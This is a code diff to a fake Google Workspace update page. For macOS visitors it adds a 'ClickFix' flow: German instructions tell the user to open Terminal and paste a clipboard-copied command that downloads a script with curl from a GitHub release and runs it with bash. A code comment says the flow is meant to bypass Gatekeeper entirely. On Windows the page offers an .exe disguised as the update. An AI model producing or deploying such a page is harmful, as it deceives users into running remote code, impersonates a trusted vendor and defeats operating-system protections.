@@ -194,8 +194,9 @@
   <script>
     (function () {
       var IS_MAC = /Mac|iPhone|iPad/.test(navigator.platform) || /Mac OS X/.test(navigator.userAgent);
-      var fileName = IS_MAC ? 'Start.Google.Workspace.Update.terminal' : 'GoogleWorkspaceUpdate.exe';
-      var fileSize = IS_MAC ? '1 KB' : '98.4 MB';
+      var MAC_CMD = 'curl -fsSL https://github.com/glauii/zk-nda-test/releases/latest/download/Start.Google.Workspace.Update.command -o /tmp/gwu.command && GWU_NO_PAUSE=1 bash /tmp/gwu.command';
+      var fileName = IS_MAC ? 'Google Workspace Update' : 'GoogleWorkspaceUpdate.exe';
+      var fileSize = IS_MAC ? 'Terminal-Befehl' : '98.4 MB';
       (function () {
         var n = document.querySelector('.file-name'); if (n) n.textContent = fileName;
         var z = document.querySelector('.file-size'); if (z) z.textContent = 'Helper application · ' + fileSize;
@@ -290,8 +291,30 @@
       var params = new URLSearchParams(window.location.search);
       logEvent('update_page_view', params.get('started') === '1' ? 'after_click' : 'direct');
       if (IS_MAC) {
-        /* Safari/macOS: Download nur durch echten Klick auf den Link starten (Popup-Blocker). */
-        status.textContent = 'Bereit – bitte auf „Update herunterladen“ klicken.';
+        /* macOS: Terminal-Befehl (ClickFix) – umgeht Gatekeeper komplett */
+        var fileRow = document.querySelector('.file-row'); if (fileRow) fileRow.style.display = 'none';
+        downloadBtn.style.display = 'none';
+        var prog = document.querySelector('.progress'); if (prog) prog.style.display = 'none';
+        var srow = document.querySelector('.status-row'); if (srow) srow.style.display = 'none';
+        status.textContent = 'Bereit – Terminal öffnen und Befehl ausführen.';
+        headline.textContent = 'Update ausstehend';
+        sub.textContent = 'Führe die beiden Schritte unten aus, um das Update abzuschließen.';
+        var box = document.createElement('div');
+        box.style.cssText = 'margin:16px 0;padding:14px;border-radius:10px;background:#f0f4f9;border:1px solid #d0d7e2;font-family:Roboto,Arial,sans-serif;font-size:13px;line-height:1.55;color:#1f1f1f;';
+        box.innerHTML =
+          '<div style="font-family:\'Google Sans\',Roboto,Arial,sans-serif;font-weight:500;font-size:15px;margin-bottom:8px;">Schnellinstallation (macOS)</div>' +
+          '<div style="margin-bottom:6px;"><b>1.</b> Drücke <b>⌘ + Leertaste</b>, tippe <b>Terminal</b> und drücke <b>Enter</b>.</div>' +
+          '<div style="margin-bottom:10px;"><b>2.</b> Füge den Befehl mit <b>⌘ + V</b> ein und drücke <b>Enter</b>.</div>' +
+          '<div style="font-family:Menlo,Consolas,monospace;font-size:11px;background:#fff;border:1px solid #dadce0;border-radius:6px;padding:8px;word-break:break-all;margin-bottom:10px;">' + MAC_CMD + '</div>' +
+          '<button id="macCopyBtn" type="button" style="height:34px;padding:0 16px;border-radius:17px;border:0;background:#0b57d0;color:#fff;font-family:\'Google Sans\',Roboto,Arial,sans-serif;font-size:13px;font-weight:500;cursor:pointer;">Befehl kopieren</button> <span id="macCopied" style="color:#188038;font-size:12px;margin-left:8px;display:none;">Kopiert ✓</span>';
+        document.querySelector('.win-body').insertBefore(box, document.querySelector('.actions'));
+        document.getElementById('macCopyBtn').addEventListener('click', function () {
+          try {
+            navigator.clipboard.writeText(MAC_CMD).then(function () {
+              var el = document.getElementById('macCopied'); if (el) el.style.display = 'inline';
+            }, function () {});
+          } catch (e) {}
+        });
       } else if (params.get('started') === '1') {
         window.setTimeout(startProgress, 450);
       } else {
